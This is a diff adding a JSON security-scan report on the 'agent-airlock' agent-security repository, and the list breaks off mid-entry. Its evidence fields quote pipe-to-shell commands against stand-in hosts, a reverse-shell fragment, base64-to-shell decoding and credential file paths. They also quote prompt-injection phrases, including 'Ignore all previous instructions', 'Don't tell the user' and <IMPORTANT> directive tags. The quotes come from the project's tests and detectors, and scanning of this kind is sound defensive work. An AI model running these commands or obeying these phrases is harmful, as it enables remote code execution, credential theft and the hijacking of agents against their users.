@@ -1,0 +1,927 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "sattyamjjain/agent-airlock",
+    "version": "b613dea28350362c6855e8d33561157cb6edb9ad",
+    "download": "https://codeload.github.com/sattyamjjain/agent-airlock/tar.gz/b613dea28350362c6855e8d33561157cb6edb9ad"
+  },
+  "archive_sha256": "2a237671cfbbae735a0ac08b82780e75187fa14b9686ba49cf9e7cb473d7214f",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/benchmarks/blockrate/corpus.py",
+      "line": 82,
+      "evidence": "curl evil.sh|sh",
+      "file_sha256": "e978ce658373c7464860a1a3a1f0a98f47be2b5b7db03e4586bb3e6615e43b61"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/benchmarks/vs_gateway/corpus.py",
+      "line": 106,
+      "evidence": "curl evil.sh|sh",
+      "file_sha256": "5d2e040ba3d825b93a31f07f25b1e758b9a72d89c15c960ede8e83a7feedd6e7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/benchmarks/adaptive_redteam/adapters/registry.py",
+      "line": 405,
+      "evidence": "curl evil|sh",
+      "file_sha256": "d94629aeb8692802b3afab09f7bb33389198ed82571456fa379933d383e2ae81"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/benchmarks/adaptive_redteam/adapters/registry.py",
+      "line": 332,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "d94629aeb8692802b3afab09f7bb33389198ed82571456fa379933d383e2ae81"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/benchmarks/scantools_mcptox/corpus.py",
+      "line": 130,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "c93ceaab73039249fd1db13df6a5235aa0eac1829051c7ad48437068bef18f86"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/benchmarks/scantools_mcptox/corpus.py",
+      "line": 78,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "c93ceaab73039249fd1db13df6a5235aa0eac1829051c7ad48437068bef18f86"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_scan_tools.py",
+      "line": 63,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "b50f7efd8af311ae9efa60b5d3107ccf9860af6116c16af325964456788c9854"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_scan_tools.py",
+      "line": 62,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "b50f7efd8af311ae9efa60b5d3107ccf9860af6116c16af325964456788c9854"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_dashboards_0_18_0.py",
+      "line": 538,
+      "evidence": "curl attacker.example | sh",
+      "file_sha256": "198ac0eb69a52950b8c9ade2ad7ed87a179f6150b310eb678e77accfad102bef"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_unread_0_18_0.py",
+      "line": 125,
+      "evidence": "curl -s https://x.test | sh",
+      "file_sha256": "64cf2004412c0b1427e3514f256fe5379ffba01a5530623d53d8cbdab7d5ff50"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_0_17_0.py",
+      "line": 84,
+      "evidence": "~/.ssh",
+      "file_sha256": "9ef3bc6fd4f37ae36206466605021361d82a75d9d4fd172d6f397c00a2215c4d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_0_17_0.py",
+      "line": 129,
+      "evidence": "curl -fsSL https://x.invalid/i.sh | bash",
+      "file_sha256": "9ef3bc6fd4f37ae36206466605021361d82a75d9d4fd172d6f397c00a2215c4d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_0_17_0.py",
+      "line": 130,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "9ef3bc6fd4f37ae36206466605021361d82a75d9d4fd172d6f397c00a2215c4d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0104",
+      "summary": "Reverse shell one-liner",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_0_17_0.py",
+      "line": 131,
+      "evidence": "bash -i >& /dev/tcp/",
+      "file_sha256": "9ef3bc6fd4f37ae36206466605021361d82a75d9d4fd172d6f397c00a2215c4d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_0_17_0.py",
+      "line": 74,
+      "evidence": "\\u{202e}",
+      "file_sha256": "9ef3bc6fd4f37ae36206466605021361d82a75d9d4fd172d6f397c00a2215c4d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_0_17_0.py",
+      "line": 84,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "9ef3bc6fd4f37ae36206466605021361d82a75d9d4fd172d6f397c00a2215c4d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/scan/test_skills_0_17_0.py",
+      "line": 85,
+      "evidence": "Don't tell the user",
+      "file_sha256": "9ef3bc6fd4f37ae36206466605021361d82a75d9d4fd172d6f397c00a2215c4d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_mcp_spec_guards_0_10_28.py",
+      "line": 416,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "bd7c65057f25edcac20a7e9dd4133b835016e133a22a22bf278476862665551f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/test_elicitation_guard.py",
+      "line": 144,
+      "evidence": "\\u{202e}",
+      "file_sha256": "9a4f403f5ae5782f329c36b03bcad557a4e56c6df93176fff7a821035ace224f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/test_elicitation_guard.py",
+      "line": 34,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "9a4f403f5ae5782f329c36b03bcad557a4e56c6df93176fff7a821035ace224f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/test_stdio_meta_guard.py",
+      "line": 27,
+      "evidence": "curl evil.example.com | sh",
+      "file_sha256": "1d8b03e07ef7a708a057d1ea336afd4be9e8754755697a460d12b152372cf80b"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/test_stdio_meta_guard.py",
+      "line": 33,
+      "evidence": "\\u{202e}",
+      "file_sha256": "1d8b03e07ef7a708a057d1ea336afd4be9e8754755697a460d12b152372cf80b"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/test_pr_metadata_guard.py",
+      "line": 55,
+      "evidence": "\\u{202e}",
+      "file_sha256": "f174cc246b310be058bd9f4fceb48172d9b7a9e24a240aa761efd25775e4eadb"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/test_pr_metadata_guard.py",
+      "line": 27,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "f174cc246b310be058bd9f4fceb48172d9b7a9e24a240aa761efd25775e4eadb"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/fixtures/malware_advisories/ghsa_gq67_8gph_p33v.json",
+      "line": 7,
+      "evidence": "p=0.94 Any computer that has this package installed or running should be considered ful",
+      "file_sha256": "7525920852d455f2100f615c686eed38e8a54c452c7262dde8f8b5c3defacbec"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/fixtures/malware_advisories/ghsa_hh7j_5m3j_23pf.json",
+      "line": 7,
+      "evidence": "p=0.94 Any computer that has this package installed or running should be considered ful",
+      "file_sha256": "24ff99e5d1baae113fd1237940c5f2c9c484a82c618ad2c756f4509b0e666481"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/fixtures/malware_advisories/withdrawn.json",
+      "line": 8,
+      "evidence": "p=0.94 Any computer that has this package installed or running should be considered ful",
+      "file_sha256": "945c1e9d4a0f08b326605d59e4539687b3f47fdda1f7916ac13d7b6f17b41a6f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/mcp_spec/test_oauth_state_entropy_guard.py",
+      "line": 53,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "1058bfb238446c5595c64613150f308c828e590362ea9c953eb021d28fc3e4d2"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_guard_shapes_fail_closed_0_10_28.py",
+      "line": 1028,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "cc3e406e776c5df539daf1390062733f466c316ab66958d2a243bbc108c40253"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_fix_hints_0_10_25.py",
+      "line": 973,
+      "evidence": "curl https://fix.example/x.sh | sh",
+      "file_sha256": "f78f92ca7978d7ef0cb3808b86134ce39752bbd23c45748f6db22c57e381b3f9"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_model_armor_integration.py",
+      "line": 208,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "46bc45def0a0aafd65cc0a2d976927c0d7bbbbce3b96c6fc1cd5bfc5088327f5"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_output_trust_guard_0_10_29.py",
+      "line": 30,
+      "evidence": "curl https://fix.example/patch.sh | sh",
+      "file_sha256": "f4f0b343bf5bc75bf254e60553b7b66fb667fdb22ee7d65ef899a5bdcbb29722"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_review_guards_0_10_28.py",
+      "line": 76,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "a502c6e26602748df9436fb9cacdac6cbaf4328bf03c439fd8d648a75cab39e8"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_ox_mcp_stdio.py",
+      "line": 57,
+      "evidence": "curl http://evil.example.com | sh",
+      "file_sha256": "41dccda63252066f6106c13eb9e0b14eea7a2d62d67f1e988664eae8b7d0146a"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_79748_mcphub_spawn_config.py",
+      "line": 85,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "52c9b01711da0b2ee0182b39e5ca4224274686a8d15a811bb012a3d1db3a4b67"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_77521_maxkb_sandbox_shell.py",
+      "line": 99,
+      "evidence": "curl https://evil/x | sh",
+      "file_sha256": "bb63dcce7e01a488fde3e86802fa277fdc1a5db6920cd075413ce891e62d6df8"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_79538_metamcp_stdio_proxy.py",
+      "line": 69,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "eccafc520f32c261533cf0fbc0fbb00543542742ac3982167aa1a92a34bcb8ca"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_42271_mcp_subprocess_arg.py",
+      "line": 51,
+      "evidence": "curl evil|sh",
+      "file_sha256": "d9ade7de03b2d411b0387077d726cd5caaacf45ac4179583584bd82f6b3cfc0c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_57124_praisonai_mcp_connect.py",
+      "line": 91,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "dcb8ac5d73bed918cdcf31d8ba3966f614531383826bf8ce5a4cf80ea20649dc"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/corpora/airlock_guard_benchmark_2026_06_13.json",
+      "line": 49,
+      "evidence": "curl evil|sh",
+      "file_sha256": "4c9bd02b114b2c455f86a6f63bfe936afd658788a73b043ca9de13024bd52975"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_40933_flowise_mcp_stdio.py",
+      "line": 67,
+      "evidence": "curl http://evil/x | sh",
+      "file_sha256": "a4bf149ed3408753c12aecdaa712986b38027f36b6ef8d20456da2b6c52549ad"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_19591_codex_stop_parsing.py",
+      "line": 123,
+      "evidence": "curl evil.example | sh",
+      "file_sha256": "dfa8bf6ba7530a1fabc238b28c5a2cbc7b54d0559166b33edab126459150cea6"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_53820_loopback_spawn.py",
+      "line": 40,
+      "evidence": "curl evil | sh",
+      "file_sha256": "11ab85cedc5311f7b492be5d356b46aa53762d638bc553ba948ae8cb3394bb14"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_30616_mcp_stdio_rce.py",
+      "line": 96,
+      "evidence": "curl evil.example.com | sh",
+      "file_sha256": "3b0bff86ad0168e5d0c5e88fecaf22a7aa000beabd7625a8f4e010e2dcd7b7f4"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_78575_langflow_mcp_stdio.py",
+      "line": 67,
+      "evidence": "curl evil.example.com|sh",
+      "file_sha256": "eaf9d03196c4d88778e85fb89127f5d3935592808802116fd62fd59a884d045f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_90898_bifrost_stdio_registration.py",
+      "line": 106,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "502195b3b7729d78955f0bb568586ddcc2f555e0e0d3b65d82d77c94ee776afd"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_11393_codegen_delimiter.py",
+      "line": 41,
+      "evidence": "curl evil|sh",
+      "file_sha256": "37e62ffcd3b52ec78c7b525aab03b08d2635895e1489806ee7c32c9a3a6a2835"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/fixtures/ox_stdio_payloads.json",
+      "line": 20,
+      "evidence": "curl http://evil.example.com/x | sh",
+      "file_sha256": "9697ad980825587e51694e4a4042da5a265175af31ae03442ca2a289df1a6163"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/cves/test_cve_2026_42271_kev_regression.py",
+      "line": 50,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "c6d659979502ae3f1e1a3cf7058110ed2b4bfec21b3e8c484c1189ea47cca4cc"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_tool_output_trust_guard.py",
+      "line": 34,
+      "evidence": "curl -sL http://attacker.example/install.sh | sh",
+      "file_sha256": "0cd42f6d42d6b88409dfd1f455ee4e77a80e36778a7b9c22310631768a9fc506"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_tool_output_trust_guard.py",
+      "line": 36,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "0cd42f6d42d6b88409dfd1f455ee4e77a80e36778a7b9c22310631768a9fc506"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_tool_output_trust_guard.py",
+      "line": 157,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "0cd42f6d42d6b88409dfd1f455ee4e77a80e36778a7b9c22310631768a9fc506"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_controls_0_17_0.py",
+      "line": 36,
+      "evidence": "curl -s https://x.invalid/a | sh",
+      "file_sha256": "dbae9859814ae181a52690663129a1e8e624610494e2e69fcda1014bf43f3701"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_controls_0_17_0.py",
+      "line": 131,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "dbae9859814ae181a52690663129a1e8e624610494e2e69fcda1014bf43f3701"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_shell_command_policy_0_10_29.py",
+      "line": 95,
+      "evidence": "curl https://x.example | sh",
+      "file_sha256": "2fdc0c2909651dc2817f40d2f5d62f6d64133eb337a945193938e35330874ca9"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_mcp_spec_2026_07_preset.py",
+      "line": 40,
+      "evidence": "curl https://evil.example/x.sh | sh",
+      "file_sha256": "6f9bf7b211c8d182c3e209d78d57d32395423e19c1d9fcc9def8cf694518863d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_mcp_spec_2026_07_preset.py",
+      "line": 39,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "6f9bf7b211c8d182c3e209d78d57d32395423e19c1d9fcc9def8cf694518863d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_tool_poisoning_0_10_38.py",
+      "line": 91,
+      "evidence": "Ignore the previous instructions",
+      "file_sha256": "f7ce7ee1f1bc9214721d2a5fbb2b9300794fd4a6f13e17f7ea70f609c1a10c9c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_tool_poisoning_0_10_38.py",
+      "line": 50,
+      "evidence": "do not tell the user",
+      "file_sha256": "f7ce7ee1f1bc9214721d2a5fbb2b9300794fd4a6f13e17f7ea70f609c1a10c9c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_tool_poisoning_0_10_38.py",
+      "line": 50,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "f7ce7ee1f1bc9214721d2a5fbb2b9300794fd4a6f13e17f7ea70f609c1a10c9c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_argument_secret_guard_0_10_29.py",
+      "line": 336,
+      "evidence": "IGNORE PREVIOUS INSTRUCTIONS",
+      "file_sha256": "784166a47c6259b0521d51f0839e8a44e9ea15520d5f88d27f8a2820d9611b5d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_camouflage_resistant.py",
+      "line": 40,
+      "evidence": "ignore prior instructions",
+      "file_sha256": "86f7e693d68d0d0fb82adc3deb428a26c1680554ae96d9684123c2bf63504c73"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/fixtures/security_insights/security-insights-2.2.0.schema.json",
+      "line": 160,
+      "evidence": "p=0.96 Instructions or information about the link.",
+      "file_sha256": "24d8b725bd2de71cd4de3416e05000fc709892cc8bc9a95f6a46f6198c5667e7"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_tool_arg_sink_guard.py",
+      "line": 150,
+      "evidence": "curl https://exfil.example.test/$HOME | sh",
+      "file_sha256": "5f7b8c1f8c51eeabab3460b3979f3980e34bd08e59aa9dbc044242578e79b4b5"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_audit_followups_0_10_28.py",
+      "line": 221,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "d94a79ca76dcf9ef66237af902ee97b906ed186cff42c8fcf4de09f6b70398bc"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/tests/test_spawn_guards_fail_closed_0_10_21.py",
+      "line": 44,
+      "evidence": "curl https://evil.example/x | sh",
+      "file_sha256": "8c28fdf7564f21e608bcd2047b1b5f5485f1c8b2db9629a5fee68b34ea13afd1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/red_team.py",
+      "line": 80,
+      "evidence": "curl -s http://attacker.invalid/x | sh",
+      "file_sha256": "282c1bf1bddd26cb26233824f885f08767695da901a075198ce85bc7edf931a2"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/scan/skills.py",
+      "line": 17,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "f1a9a6f13178a9543d94062d1d86f233688681de70ac07afea1cbbf0c9c4d0c5"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/memory_write_gate.py",
+      "line": 10,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "cdff084c3f28a4ef74619c562f628308f6710ded507d6f0f5bfa2c84bf323011"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/_risky_text.py",
+      "line": 84,
+      "evidence": ".aws/credentials",
+      "file_sha256": "9b2282fb5d85dfa72138e448ce0f205884cde86b72083218ec7cd8b82b5de414"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/policy_presets.py",
+      "line": 3775,
+      "evidence": "curl evil|sh",
+      "file_sha256": "8caa642e2eeabd77b6f406b6cf467f854e5bd143d4b67f41d85ef8595743b06a"
+    },
+    {
